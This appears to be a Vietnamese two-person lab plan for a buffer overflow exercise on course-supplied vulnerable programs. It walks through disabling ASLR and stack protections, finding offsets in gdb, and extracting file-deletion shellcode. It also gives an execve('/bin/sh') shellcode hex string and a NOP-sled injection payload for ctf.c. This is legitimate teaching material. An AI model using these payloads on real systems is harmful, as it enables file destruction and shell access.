@@ -1,0 +1,228 @@
+KẾ HOẠCH CHI TIẾT — LAB CODE INJECTION (Buffer Overflow)
+2 bài: Lab#2 file_del.asm + ctf.c | Môi trường: Ubuntu 24.04 (WSL2), 2 người thực hiện
+
+Báo cáo: gộp chung 1 file Word, nộp sau khi hoàn thành cả 2 bài. File này chỉ là plan kỹ thuật — làm theo đúng thứ tự, copy lệnh chạy trực tiếp.
+
+0. SETUP MÔI TRƯỜNG (cả 2 người làm, song song, ~15 phút)
+0.1. Cài thiếu + tắt ASLR
+bash
+sudo apt update
+sudo apt install -y zsh gcc-multilib nasm gdb git
+sudo sysctl -w kernel.randomize_va_space=0
+cat /proc/sys/kernel/randomize_va_space   # phải in ra 0
+0.2. Cài GDB-PEDA (giúp đọc stack dễ hơn nhiều)
+bash
+git clone https://github.com/longld/peda.git ~/peda
+echo "source ~/peda/peda.py" >> ~/.gdbinit
+0.3. Tạo thư mục làm việc
+bash
+mkdir -p ~/lab2 && cd ~/lab2
+# copy vào đây: aslr.c, pattern.c, vuln.c, file_del.asm, ctf.c
+0.4. Lệnh build chuẩn (ghi nhớ — dùng lại nhiều lần)
+
+⚠️ Khác biệt quan trọng so với README gốc (viết cho Ubuntu 16.04): gcc 13 trên Ubuntu 24.04 mặc định bật PIE, bắt buộc phải thêm -no-pie, nếu không địa chỉ return sẽ không cố định dù đã tắt ASLR.
+
+bash
+gcc aslr.c  -o aslr.out  -m32
+gcc pattern.c -o pattern.out -m32 -fno-stack-protector -z execstack -no-pie -mpreferred-stack-boundary=2
+gcc vuln.c  -o vuln.out  -m32 -fno-stack-protector -z execstack -no-pie -mpreferred-stack-boundary=2
+gcc ctf.c   -o ctf.out   -m32 -fno-stack-protector -z execstack -no-pie -mpreferred-stack-boundary=2
+1. GIAI ĐOẠN CHUNG — Làm quen ASLR & kỹ thuật tìm offset (cả 2 người, ~30 phút)
+1.1. Minh hoạ ASLR (aslr.c)
+bash
+sudo sysctl -w kernel.randomize_va_space=2   # bật ASLR
+./aslr.out
+./aslr.out
+./aslr.out   # chạy 3 lần — địa chỉ stack/heap sẽ khác nhau mỗi lần
+
+sudo sysctl -w kernel.randomize_va_space=0   # tắt ASLR lại (BẮT BUỘC để làm tiếp)
+./aslr.out
+./aslr.out   # chạy lại 2 lần — địa chỉ phải GIỐNG NHAU
+
+📸 Chụp lại 5 kết quả này → đưa vào báo cáo phần "minh hoạ ASLR".
+
+1.2. Luyện kỹ thuật tìm offset bằng pattern (pattern.c)
+bash
+# Thử input tăng dần để tìm sơ bộ:
+./pattern.out $(python3 -c "print('A'*20)")
+./pattern.out $(python3 -c "print('A'*30)")
+
+# Dùng pattern độc nhất "AaBb" thay vì toàn 'A' để xác định CHÍNH XÁC offset
+gdb -q ./pattern.out
+
+Trong gdb:
+
+gdb
+(gdb) break *main+0
+(gdb) run $(python3 -c "print('AaBb'*4)")
+(gdb) disassemble main
+# tìm dòng strcpy, đặt breakpoint ngay SAU strcpy
+(gdb) break *<địa_chỉ_sau_strcpy>
+(gdb) continue
+(gdb) print pattern
+# Nếu in ra 0x41614262 ("Bb" đảo byte little-endian) -> đã trùng đúng vị trí biến pattern
+(gdb) print &buffer
+(gdb) print &pattern
+# Tính offset = địa chỉ pattern - địa chỉ buffer
+(gdb) quit
+
+⚠️ Lưu ý ghi vào báo cáo: int pattern không được khởi tạo và có thể không nằm liền kề buffer theo đúng thứ tự khai báo — compiler có quyền sắp xếp lại biến cục bộ trên stack.
+
+2. NGƯỜI 1 — file_del.asm (chuẩn bị shellcode xoá file) — ~2 tiếng 15 phút
+2.1. Build và test độc lập (20 phút)
+bash
+cd ~/lab2
+nasm -f elf32 file_del.asm -o file_del.o
+ld -m elf_i386 file_del.o -o file_del
+
+# Tạo file test để xác minh shellcode hoạt động
+touch dummyfile
+ls -la dummyfile          # xác nhận file tồn tại
+./file_del
+ls -la dummyfile          # phải báo "No such file or directory" -> shellcode chạy đúng
+2.2. Đọc hiểu code (ghi vào báo cáo, 10 phút)
+nasm
+mov eax, 10      ; syscall number 10 = sys_unlink
+mov ebx, _filename  ; con trỏ tới tên file cần xoá
+int 0x80         ; gọi syscall
+
+→ Đây là lời gọi syscall trực tiếp qua int 0x80 (interrupt 32-bit Linux), không qua libc.
+
+2.3. Trích xuất shellcode dạng hex (10 phút)
+bash
+for i in $(objdump -d file_del | grep "^ " | cut -f2); do echo -n '\x'$i; done; echo
+
+📋 Copy chuỗi hex in ra, lưu vào file text:
+
+bash
+for i in $(objdump -d file_del | grep "^ " | cut -f2); do echo -n '\x'$i; done > shellcode_delete.txt
+echo >> shellcode_delete.txt
+cat shellcode_delete.txt
+2.4. Sửa tên file mục tiêu theo đề bài CTF (30 phút)
+
+Mở file_del.asm, sửa dòng:
+
+nasm
+_filename:
+    db 'dummyfile',0
+
+→ đổi 'dummyfile' thành tên file thật cần xoá trong đề CTF (ví dụ 'flag1.txt', 0 kết thúc chuỗi vẫn giữ nguyên).
+
+bash
+nasm -f elf32 file_del.asm -o file_del.o
+ld -m elf_i386 file_del.o -o file_del
+
+# test lại
+touch flag1.txt
+./file_del
+ls -la flag1.txt    # phải báo lỗi not found
+
+# trích xuất lại hex (độ dài shellcode sẽ thay đổi do tên file khác độ dài)
+for i in $(objdump -d file_del | grep "^ " | cut -f2); do echo -n '\x'$i; done > shellcode_delete_final.txt
+echo >> shellcode_delete_final.txt
+cat shellcode_delete_final.txt
+wc -c shellcode_delete_final.txt    # đếm số byte, cần số này để tính padding ở bước 3
+2.5. Bàn giao cho Người 2 (10 phút)
+
+Gửi 2 thông tin:
+
+Chuỗi hex shellcode (file shellcode_delete_final.txt)
+Số byte của shellcode (lệnh wc -c, trừ 1 ký tự \n cuối nếu có)
+3. NGƯỜI 2 — vuln.c (luyện tập) → ctf.c (bài thật) — ~2 tiếng 30 phút
+3.1. Luyện tập trên vuln.c trước (30 phút)
+bash
+cd ~/lab2
+./vuln.out $(python3 -c "print('A'*70)")
+./vuln.out $(python3 -c "print('A'*76)")   # thử tăng dần quanh ngưỡng buf[64]
+
+Tìm offset chính xác bằng gdb:
+
+bash
+gdb -q ./vuln.out
+gdb
+(gdb) run $(python3 -c "print('A'*72 + 'BBBB')")
+# nếu segfault, kiểm tra EIP:
+(gdb) info registers eip
+# nếu EIP = 0x42424242 ("BBBB") -> offset = 72 là chính xác
+(gdb) quit
+
+Chèn shellcode spawn shell có sẵn (shellcode.txt) để luyện:
+
+bash
+gdb -q ./vuln.out
+gdb
+(gdb) break *main
+(gdb) run $(python3 -c "print('\x90'*20 + '\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31\xd2\x31\xc0\xb0\x0b\xcd\x80' + 'A'*(72-20-27) + '\xff\xff\xff\xff')")
+(gdb) x/80xb $esp
+
+Quan sát vùng nhớ, tìm vị trí 4 byte 0xff 0xff 0xff 0xff (placeholder của return address) trong output, lấy địa chỉ dòng đó, rồi tìm địa chỉ bắt đầu của chuỗi NOP (\x90) — đó sẽ là giá trị cần ghi đè vào return address.
+
+gdb
+(gdb) set *(int*)<địa_chỉ_của_return_address> = <địa_chỉ_vùng_NOP>
+(gdb) continue
+$ whoami           # nếu ra shell mới (gdb hiện prompt khác) -> THÀNH CÔNG
+$ exit
+(gdb) quit
+
+✅ Nếu bước này ra được shell → kỹ thuật đã nắm vững, chuyển sang ctf.out.
+
+3.2. Phân tích ctf.c (10 phút)
+bash
+gcc ctf.c -o ctf.out -m32 -fno-stack-protector -z execstack -no-pie -mpreferred-stack-boundary=2
+Lỗ hổng nằm ở vuln(char* s) → strcpy(buf,s) với buf[100].
+myfunc(int p, int q) là hàm kiểm tra flag độc lập, không nằm trong luồng gọi từ main → vuln qua argv[1]. Không cần quan tâm tới myfunc khi khai thác qua buffer overflow.
+3.3. Tìm offset cho ctf.out (30 phút)
+bash
+./ctf.out $(python3 -c "print('A'*100)")
+./ctf.out $(python3 -c "print('A'*108)")   # thử tăng dần quanh ngưỡng buf[100]
+bash
+gdb -q ./ctf.out
+gdb
+(gdb) run $(python3 -c "print('A'*104 + 'BBBB')")
+(gdb) info registers eip
+# Điều chỉnh số 104 tăng/giảm tới khi EIP = 0x42424242
+(gdb) quit
+
+Ghi lại offset chính xác tìm được (gọi là OFFSET).
+
+3.4. Ghép shellcode xoá file từ Người 1 (30 phút)
+
+Công thức payload:
+
+NOP sled (đệm) + shellcode_delete_final (từ Người 1) + padding 'A' (bù đủ tới OFFSET) + placeholder return address
+bash
+gdb -q ./ctf.out
+gdb
+(gdb) break *main
+(gdb) run $(python3 -c "print('\x90'*20 + '\x31\xc0\x50\x68...<shellcode xoá file>...\x80' + 'A'*(OFFSET-20-<số_byte_shellcode>) + '\xff\xff\xff\xff')")
+(gdb) x/80xb $esp
+
+Tìm địa chỉ vùng NOP sled trong output (x/80xb $esp).
+
+gdb
+(gdb) set *(int*)<địa_chỉ_return_address> = <địa_chỉ_vùng_NOP>
+(gdb) continue
+3.5. Kiểm chứng kết quả (10 phút)
+bash
+ls -la flag1.txt     # (hoặc tên file mục tiêu) -- phải báo "No such file or directory"
+
+📸 Chụp lại toàn bộ log gdb + kết quả ls trước/sau làm bằng chứng cho báo cáo.
+
+4. TỔNG HỢP BÁO CÁO (cả 2 người, sau khi cả 2 phần xong)
+
+Nội dung cần có trong báo cáo Word chung (2 bài gộp 1 file):
+
+Giới thiệu chung: buffer overflow là gì, vì sao cần tắt ASLR/stack-protector/NX để minh hoạ
+Minh hoạ ASLR (ảnh chụp mục 1.1)
+Kỹ thuật tìm offset bằng pattern (mục 1.2) + áp dụng cho vuln.c, ctf.c
+Phần Người 1: giải thích file_del.asm, cách sinh shellcode hex, test độc lập
+Phần Người 2: phân tích ctf.c, tìm offset, log gdb chèn shellocode
+Kết quả cuối: ảnh chụp file bị xoá thành công
+Khó khăn gặp phải khi chuyển từ Ubuntu 16.04 (README gốc) sang Ubuntu 24.04 (PIE, thiếu zsh, ASLR mặc định bật) và cách khắc phục
+5. TỔNG THỜI GIAN DỰ KIẾN
+Giai đoạn	Thời gian
+Setup môi trường (chung)	15 phút
+ASLR + pattern (chung)	30 phút
+Người 1 — file_del.asm	2h15
+Người 2 — vuln.c + ctf.c	2h30
+Tổng (chạy song song 2 người)	~3 tiếng
